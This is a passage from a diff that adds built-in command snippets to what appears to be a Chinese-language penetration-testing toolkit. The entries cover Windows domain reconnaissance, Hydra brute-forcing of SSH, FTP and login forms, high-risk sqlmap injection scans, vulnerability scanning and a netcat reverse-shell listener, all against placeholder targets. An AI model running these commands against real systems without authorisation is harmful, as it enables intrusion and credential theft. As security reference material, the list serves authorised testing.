+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f5c61757e00a",
+      "category": "内网渗透",
+      "title": "查看域管理员组",
+      "command": "net group \"Domain Admins\" /domain",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bef63281db89",
+      "category": "内网渗透",
+      "title": "查看密码策略",
+      "command": "net accounts",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-3f98a648bf57",
+      "category": "内网渗透",
+      "title": "查看局域网主机",
+      "command": "net view",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-9e5d8deec0c6",
+      "category": "内网渗透",
+      "title": "查看当前会话信息",
+      "command": "query session",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f4034afbd722",
+      "category": "内网渗透",
+      "title": "查看当前时间和域同步状态",
+      "command": "net time",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-df2b812b0f0c",
+      "category": "内网渗透",
+      "title": "查看当前用户的组信息",
+      "command": "whoami /groups",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0010a3aa09f9",
+      "category": "内网渗透",
+      "title": "查看当前登录用户",
+      "command": "query user",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5223ce8e9fab",
+      "category": "内网渗透",
+      "title": "查看所有环境变量",
+      "command": "set",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8b05051d5817",
+      "category": "内网渗透",
+      "title": "查看所有端口和连接状态",
+      "command": "netstat -ano",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ad055b7f769f",
+      "category": "内网渗透",
+      "title": "查看所有网络适配器信息",
+      "command": "ipconfig /all",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f49a46505f0c",
+      "category": "内网渗透",
+      "title": "查看无线网络配置",
+      "command": "netsh wlan show profile",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8cc9ca408672",
+      "category": "内网渗透",
+      "title": "查看最近的安全日志",
+      "command": "wevtutil qe Security /c:5 /rd:true /f:text",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-76d3ca04eb43",
+      "category": "内网渗透",
+      "title": "查看管理员组成员",
+      "command": "net localgroup administrators",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ce148787c79b",
+      "category": "内网渗透",
+      "title": "查看管理员账户信息",
+      "command": "net user administrator /domain",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-43ca99c3ecec",
+      "category": "内网渗透",
+      "title": "查看详细进程信息",
+      "command": "tasklist /v",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-a1b46dc0fa67",
+      "category": "内网渗透",
+      "title": "查看路由表",
+      "command": "route print",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f1b0617a49dc",
+      "category": "内网渗透",
+      "title": "查看远程主机共享资源",
+      "command": "net view \\\\192.168.1.1",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-fd48e67237d4",
+      "category": "内网渗透",
+      "title": "查看远程桌面服务状态",
+      "command": "netstat -ano | findstr :3389",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-59bd970af6c4",
+      "category": "内网渗透",
+      "title": "查看防火墙配置",
+      "command": "netsh firewall show config",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6dbf2aa20072",
+      "category": "内网渗透",
+      "title": "获取用户账户和 SID 信息",
+      "command": "wmic useraccount get name,sid",
+      "note": "",
+      "tags": [
+        "内网",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8914fdf2169c",
+      "category": "工具命令",
+      "title": "Amass 子域名枚举",
+      "command": "amass enum -d example.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d58577d0afd5",
+      "category": "工具命令",
+      "title": "DNS 枚举工具",
+      "command": "dnsrecon -d example.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-dbc83b4cb914",
+      "category": "工具命令",
+      "title": "Gobuster 执行 Web 目录爆破",
+      "command": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-606331c73612",
+      "category": "工具命令",
+      "title": "Gobuster 目录爆破",
+      "command": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-aea5ba682c81",
+      "category": "工具命令",
+      "title": "Hydra 爆破 POST 表单",
+      "command": "hydra -l admin -P pass.txt target.com http-post-form \"/login:username=^USER^&password=^PASS^:F=Login failed\"",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-65e1127e4b04",
+      "category": "工具命令",
+      "title": "Nikto 执行 XSS 和 SQL 漏洞检测",
+      "command": "nikto -h http://target.com -e XSS,SQL",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-1b5650d7e3c1",
+      "category": "工具命令",
+      "title": "Nikto 执行跨站脚本（XSS）检测",
+      "command": "nikto -h http://target.com -e XSS",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-1fbe83564f4d",
+      "category": "工具命令",
+      "title": "Nikto 漏扫工具",
+      "command": "nikto -h http://target.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-55c842d7e845",
+      "category": "工具命令",
+      "title": "ffuf 使用字典进行目录爆破",
+      "command": "ffuf -u http://target.com/FUZZ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-1590368e9c1d",
+      "category": "工具命令",
+      "title": "使用 Hydra 对 FTP 服务进行密码暴力破解",
+      "command": "hydra -l admin -P pass.txt ftp://target.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "密码",
+        "破解"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0a1690a581c9",
+      "category": "工具命令",
+      "title": "使用 Hydra 对 SSH 服务进行暴力破解",
+      "command": "hydra -L users.txt -P pass.txt ssh://target.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "密码",
+        "破解"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-a38540bfb8a5",
+      "category": "工具命令",
+      "title": "使用 SQLmap 执行更高风险的 SQL 注入测试",
+      "command": "sqlmap --batch --risk=3 --level=5 -u \"http://target.com?id=1\"",
+      "note": "",
+      "tags": [
+        "工具",
+        "SQL",
+        "注入"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-65bf38e2f8eb",
+      "category": "工具命令",
+      "title": "使用 WPScan 执行 WordPress 插件漏洞扫描",
+      "command": "wpscan --url http://target.com --enumerate vp",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f57f6b0a93ec",
+      "category": "工具命令",
+      "title": "使用 dirb 执行目录爆破",
+      "command": "dirb http://target.com /usr/share/wordlists/dirb/big.txt",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0a096dfb823c",
+      "category": "工具命令",
+      "title": "列出 WordPress 插件信息",
+      "command": "wpscan --url http://target.com --enumerate t",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "WordPress"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-168fdbdd203b",
+      "category": "工具命令",
+      "title": "列出 WordPress 插件的漏洞",
+      "command": "wpscan --url http://target.com --enumerate p",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5b9a578a3ba9",
+      "category": "工具命令",
+      "title": "列出 WordPress 用户信息",
+      "command": "wpscan --url http://target.com --enumerate u",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "WordPress"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ed5b58e95e62",
+      "category": "工具命令",
+      "title": "启动 Burp Suite，设置最大内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "设置"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-51389965ef5c",
+      "category": "工具命令",
+      "title": "启动 BurpSuite 代理工具",
+      "command": "burpsuite",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-07d010c7a859",
+      "category": "工具命令",
+      "title": "启动 BurpSuite 设置内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "性能"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4e80cb8cab9a",
+      "category": "工具命令",
+      "title": "启动 Metasploit 控制台",
+      "command": "msfconsole",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d2ad44e47820",
+      "category": "工具命令",
+      "title": "在 Exploit-DB 搜索 XSS 漏洞利用代码",
+      "command": "searchsploit XSS",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "XSS"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-fad2b029300c",
+      "category": "工具命令",
+      "title": "域名注册信息查询",
+      "command": "whois example.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-4ab3bbd989b3",
+      "category": "工具命令",
+      "title": "基于请求文件的 SQL 注入检测",
+      "command": "sqlmap -r req.txt --level=5 --risk=3",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-933aecf696ee",
+      "category": "工具命令",
+      "title": "子域名收集工具",
+      "command": "subfinder -d example.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d01830ef5c64",
+      "category": "工具命令",
+      "title": "快速扫描所有端口",
+      "command": "nmap -sS -T4 -p- 192.168.1.1",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0d84d78c3258",
+      "category": "工具命令",
+      "title": "批量探测 HTTP 状态和标题",
+      "command": "httpx -l urls.txt -status -title -ip",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b2b9a79ca3ef",
+      "category": "工具命令",
+      "title": "搜索引擎情报收集",
+      "command": "theHarvester -d example.com -b google",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-632f924a03a1",
+      "category": "工具命令",
+      "title": "敏感目录扫描",
+      "command": "dirsearch -u http://target.com -e php,asp,aspx",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-713f207fd120",
+      "category": "工具命令",
+      "title": "服务版本探测与操作系统识别",
+      "command": "nmap -sV -A 192.168.1.1",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ad286bed5231",
+      "category": "工具命令",
+      "title": "查找 WordPress 相关漏洞",
+      "command": "searchsploit wordpress",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2d70bbcea3cc",
+      "category": "工具命令",
+      "title": "检测 HTTP 服务相关的漏洞",
+      "command": "nmap -p 80,443 --script http-vuln* 192.168.1.1",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8c7385c98d20",
+      "category": "工具命令",
+      "title": "漏洞探测脚本扫描",
+      "command": "nmap --script vuln 192.168.1.1",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-ecbf10268d4a",
+      "category": "工具命令",
+      "title": "漏洞搜索数据库命令",
+      "command": "exploitdb",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0652b0569526",
+      "category": "工具命令",
+      "title": "目录爆破工具 ffuf",
+      "command": "ffuf -u http://target.com/FUZZ -w dict.txt",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-977dd10c0e78",
+      "category": "工具命令",
+      "title": "自动化 SQL 注入测试",
+      "command": "sqlmap -u \"http://target.com/id=1\" --batch",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8c22766d626e",
+      "category": "工具命令",
+      "title": "设置 BurpSuite 的最大内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "note": "",
+      "tags": [
+        "工具",
+        "Web",
+        "代理"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-de89ea435543",
+      "category": "工具命令",
+      "title": "识别网站中间件信息",
+      "command": "whatweb http://target.com",
+      "note": "",
+      "tags": [
+        "工具",
+        "命令"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-e03a97be7a07",
+      "category": "工具命令",
+      "title": "通过代理使用 SQLmap 进行 SQL 注入检测",
+      "command": "sqlmap --proxy http://127.0.0.1:8080 -u \"http://target.com?id=1\" --batch",
+      "note": "",
+      "tags": [
+        "工具",
+        "SQL",
+        "代理"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0e4012312aa9",
+      "category": "工具命令",
+      "title": "通过代理运行 SQLmap 进行 SQL 注入测试",
+      "command": "sqlmap -u \"http://target.com?id=1\" --batch --proxy http://127.0.0.1:8080",
+      "note": "",
+      "tags": [
+        "工具",
+        "SQL",
+        "代理"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-579273adbd16",
+      "category": "其他命令",
+      "title": "Ping 扫描指定子网中的所有主机",
+      "command": "nmap -sP 192.168.0.0/24",
+      "note": "",
+      "tags": [
+        "网络",
+        "扫描"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-24f9c76edea5",
+      "category": "其他命令",
+      "title": "使用 gzip 压缩文件",
+      "command": "gzip test.txt",
+      "note": "",
+      "tags": [
+        "文件",
+        "压缩"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-095673ce0546",
+      "category": "其他命令",
+      "title": "使用 netcat 启动反向 shell 监听",
+      "command": "nc -lvnp 4444",
+      "note": "",
+      "tags": [
+        "网络",
+        "监听"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-2ecf79962b5b",
+      "category": "其他命令",
+      "title": "使用 tcpdump 捕获 80 端口的流量",
+      "command": "tcpdump -i eth0 port 80",
+      "note": "",
+      "tags": [
+        "网络",
+        "流量分析"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5dca17993936",
+      "category": "其他命令",
+      "title": "修改文件权限为可执行",
+      "command": "chmod 755 test.sh",
+      "note": "",
+      "tags": [
+        "文件",
+        "权限"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0824bf36d740",
+      "category": "其他命令",
+      "title": "创建 SSH 本地端口转发",
+      "command": "ssh -L 8080:localhost:80 user@remotehost",
+      "note": "",
+      "tags": [
+        "网络",
+        "隧道"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-bbc6b00a2ebf",
+      "category": "其他命令",
+      "title": "卸载磁盘",
+      "command": "umount /mnt/data",
+      "note": "",
+      "tags": [
+        "文件",
+        "卸载"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-d56079a5b983",
+      "category": "其他命令",
+      "title": "发送 HTTP 请求并显示响应头部",
+      "command": "curl -I http://example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "请求"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-54bb48860090",
+      "category": "其他命令",
+      "title": "启动 Wireshark 并捕获 HTTP 流量",
+      "command": "wireshark -k -Y 'http'",
+      "note": "",
+      "tags": [
+        "网络",
+        "流量分析"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-51fb57cfc168",
+      "category": "其他命令",
+      "title": "实时查看网络接口流量",
+      "command": "iftop",
+      "note": "",
+      "tags": [
+        "网络",
+        "流量监控"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b9d6623e15f5",
+      "category": "其他命令",
+      "title": "将内容写入文件",
+      "command": "echo 'Hello, World!' > test.txt",
+      "note": "",
+      "tags": [
+        "文件",
+        "操作"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-10528c068fd3",
+      "category": "其他命令",
+      "title": "将目录打包成 tar 文件",
+      "command": "tar -cvf backup.tar /path/to/directory",
